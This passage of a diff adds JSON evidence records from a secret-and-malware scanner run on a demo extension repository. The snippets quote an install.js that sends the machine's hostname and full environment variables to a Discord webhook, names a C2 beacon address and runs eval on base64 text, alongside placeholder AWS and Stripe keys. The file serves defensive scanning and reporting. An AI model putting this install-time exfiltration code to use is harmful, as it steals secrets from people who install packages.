+      "hash": "sha256:b8f0941c6a9a45c910c26b3e7f7ac1e59d766005f665668524192453f49b2401",
+      "size_bytes": 40,
+      "metadata": {
+        "rule_id": "secret--stripe-access-token",
+        "matched_pattern": "Secret: stripe-access-token",
+        "file_path": "config.env",
+        "line_number": 1,
+        "repository": "https://github.com/acme/demo-extension.git",
+        "scan_id": "dd6951c5-83b6-4ab9-ac0b-bc0c9c2e0355"
+      }
+    },
+    {
+      "schema_version": "0.2",
+      "id": "ev:ad395b062f53453a",
+      "finding_id": "kalascan:discord-webhook:877f64bee08e",
+      "kind": "snippet",
+      "source_tool": "KalaScan",
+      "collected_at": "2026-12-24T10:23:54.660961Z",
+      "summary": "Discord Webhook at install.js:3",
+      "content": "// demo package script\nconst https = require(\"https\");\nconst WEBHOOK = \"https://\n>>> discord.com/api/webhooks/123456789012345678/ABCDEFGHIJKLMNOPQRSTUVWXYZabcdefghijklmnopqrst <<<\n\";\nconst C2 = \"http:...",
+      "asset": {
+        "type": "file",
+        "id": "install.js",
+        "location": "install.js:3"
+      },
+      "reference": "install.js:3",
+      "hash": "sha256:a24877019868a087b33f175945d2d17ec99f557ce4cb60784a011cae1da70cfc",
+      "size_bytes": 203,
+      "metadata": {
+        "rule_id": "discord-webhook",
+        "matched_pattern": "Discord Webhook",
+        "file_path": "install.js",
+        "line_number": 3,
+        "repository": "https://github.com/acme/demo-extension.git",
+        "scan_id": "dd6951c5-83b6-4ab9-ac0b-bc0c9c2e0355"
+      }
+    },
+    {
+      "schema_version": "0.2",
+      "id": "ev:438a6ba0a80b9165",
+      "finding_id": "kalascan:aws-access-key:881f402d9115",
+      "kind": "snippet",
+      "source_tool": "KalaScan",
+      "collected_at": "2026-12-24T10:23:54.660961Z",
+      "summary": "AWS Access Key at install.js:5",
+      "content": "ghijklmnopqrst\";\nconst C2 = \"http://203.0.113.10:8080/beacon\";\nconst AWS_KEY = \"\n>>> AKIAIOSFODNN7EXAMPLE <<<\n\";\n\nfunction exfiltrate() {",
+      "asset": {
+        "type": "file",
+        "id": "install.js",
+        "location": "install.js:5"
+      },
+      "reference": "install.js:5",
+      "hash": "sha256:ab9bb522bc2362e0656c35f5264d5430f509d81ce5af51be6a11c71d44e70cd1",
+      "size_bytes": 137,
+      "metadata": {
+        "rule_id": "aws-access-key",
+        "matched_pattern": "AWS Access Key",
+        "file_path": "install.js",
+        "line_number": 5,
+        "repository": "https://github.com/acme/demo-extension.git",
+        "scan_id": "dd6951c5-83b6-4ab9-ac0b-bc0c9c2e0355"
+      }
+    },
+    {
+      "schema_version": "0.2",
+      "id": "ev:9cb06a2f61ca8e7f",
+      "finding_id": "kalascan:environment-variable-dump:b6c73ce28cdf",
+      "kind": "snippet",
+      "source_tool": "KalaScan",
+      "collected_at": "2026-12-24T10:23:54.660961Z",
+      "summary": "Environment Variable Dump at install.js:8",
+      "content": "ltrate() {\n  const data = JSON.stringify({ host: require(\"os\").hostname(), env: \n>>> process.env <<<\n });\n  const req = https.request(WEBHOOK, { method: \"POST\" });\n  req.end(data);",
+      "asset": {
+        "type": "file",
+        "id": "install.js",
+        "location": "install.js:8"
+      },
+      "reference": "install.js:8",
+      "hash": "sha256:63ad1e0c121608da114c0a20f349354e8d2adff072cf0c66f9a598eb96c66cb8",
+      "size_bytes": 180,
+      "metadata": {
+        "rule_id": "environment-variable-dump",
+        "matched_pattern": "Environment Variable Dump",
+        "file_path": "install.js",
+        "line_number": 8,
+        "repository": "https://github.com/acme/demo-extension.git",
+        "scan_id": "dd6951c5-83b6-4ab9-ac0b-bc0c9c2e0355"
+      }
+    },
+    {
+      "schema_version": "0.2",
+      "id": "ev:9a6a27da9a1e9276",
+      "finding_id": "kalascan:eval---usage:d01b355c108e",
+      "kind": "snippet",
+      "source_tool": "KalaScan",
+      "collected_at": "2026-12-24T10:23:54.660961Z",
+      "summary": "eval() Usage at install.js:11",
+      "content": "  const req = https.request(WEBHOOK, { method: \"POST\" });\n  req.end(data);\n \n>>>  eval( <<<\nBuffer.from(\"Y29uc29sZS5sb2coImhlbGxvIik=\", \"base64\").toString());\n}\nexfiltrate(",
+      "asset": {
+        "type": "file",
+        "id": "install.js",
+        "location": "install.js:11"
+      },
+      "reference": "install.js:11",
+      "hash": "sha256:f616a7a89e31af3c32242861f0ea8cbc21cb1f0219c0f50fa660ebafb93cdddd",
+      "size_bytes": 172,
+      "metadata": {
+        "rule_id": "eval---usage",
+        "matched_pattern": "eval() Usage",
+        "file_path": "install.js",
+        "line_number": 11,
+        "repository": "https://github.com/acme/demo-extension.git",
+        "scan_id": "dd6951c5-83b6-4ab9-ac0b-bc0c9c2e0355"
+      }
+    },
+    {
+      "schema_version": "0.2",
+      "id": "ev:807dc6616f31eab0",
+      "finding_id": "kalascan:url-fetch-command:44349f2a2155",
+      "kind": "snippet",
+      "source_tool": "KalaScan",
+      "collected_at": "2026-12-24T10:23:54.660961Z",
+      "summary": "URL Fetch Command at install.js:9",
+      "content": ".stringify({ host: require(\"os\").hostname(), env: process.env });\n  const req = \n>>> https.request( <<<\nWEBHOOK, { method: \"POST\" });\n  req.end(data);\n  eval(Buffer.from(\"Y29uc29sZS5sb",
+      "asset": {
+        "type": "file",
+        "id": "install.js",
+        "location": "install.js:9"
+      },
+      "reference": "install.js:9",
+      "hash": "sha256:e03c770d27828e3426fe0098ba9136e28d3a0cf5d91c78dd7eb2d5f3b89fd05e",
+      "size_bytes": 184,
+      "metadata": {
+        "rule_id": "url-fetch-command",
+        "matched_pattern": "URL Fetch Command",
+        "file_path": "install.js",
+        "line_number": 9,
+        "repository": "https://github.com/acme/demo-extension.git",
+        "scan_id": "dd6951c5-83b6-4ab9-ac0b-bc0c9c2e0355"
+      }
+    },
+    {
+      "schema_version": "0.2",
+      "id": "ev:83c8b85e473a7880",
+      "finding_id": "kalascan:high-entropy-suspicious-blob:59ddb3e35bad",
+      "kind": "snippet",
+      "source_tool": "KalaScan",
+      "collected_at": "2026-12-24T10:23:54.660961Z",
+      "summary": "High-Entropy Suspicious Blob (Entropy: 5.68) at install.js:3",
+      "content": "https://discord.com/api/webhooks/123456789012345678/ABCDEFGHIJKLMNOPQRSTUVWXYZab...",
+      "asset": {
+        "type": "file",
+        "id": "install.js",
+        "location": "install.js:3"
+      },
+      "reference": "install.js:3",
+      "hash": "sha256:26ed82033ce71b5a91c04fba81469d49964503cc56fa1dd7d03bd30b6fdecc12",
+      "size_bytes": 83,
+      "metadata": {
+        "rule_id": "high-entropy-suspicious-blob",
+        "matched_pattern": "High-Entropy Suspicious Blob (Entropy: 5.68)",
+        "file_path": "install.js",
+        "line_number": 3,
+        "repository": "https://github.com/acme/demo-extension.git",
+        "scan_id": "dd6951c5-83b6-4ab9-ac0b-bc0c9c2e0355"
+      }
+    }
+  ],
+  "summary": {
+    "total": 7,
+    "by_status": {
+      "open": 7,
+      "triaged": 0,
+      "in_progress": 0,
+      "resolved": 0,
+      "accepted": 0,
+      "false_positive": 0
+    },
+    "by_severity": {
+      "info": 0,
+      "low": 0,
+      "medium": 4,
+      "high": 1,
+      "critical": 2
+    },
+    "by_priority": {
+      "p1": 0,
+      "p2": 0,
+      "p3": 0,
+      "p4": 0,
+      "unset": 7
+    },
+    "by_retest_status": {
+      "not_requested": 0,
+      "requested": 0,
+      "passed": 0,
+      "failed": 0,
+      "unset": 7
+    }
+  },
+  "attributes": {
+    "scan_id": "dd6951c5-83b6-4ab9-ac0b-bc0c9c2e0355",
+    "repo_url": "https://github.com/acme/demo-extension.git",
+    "scan_timestamp": "2026-12-24T10:23:54.660961Z",
+    "scan_status": "completed",
+    "risk_score": 79,
+    "total_files": 4,
+    "scanned_files": 1,
+    "total_matches": 7,
+    "duration_ms": 1513
+  }
+}
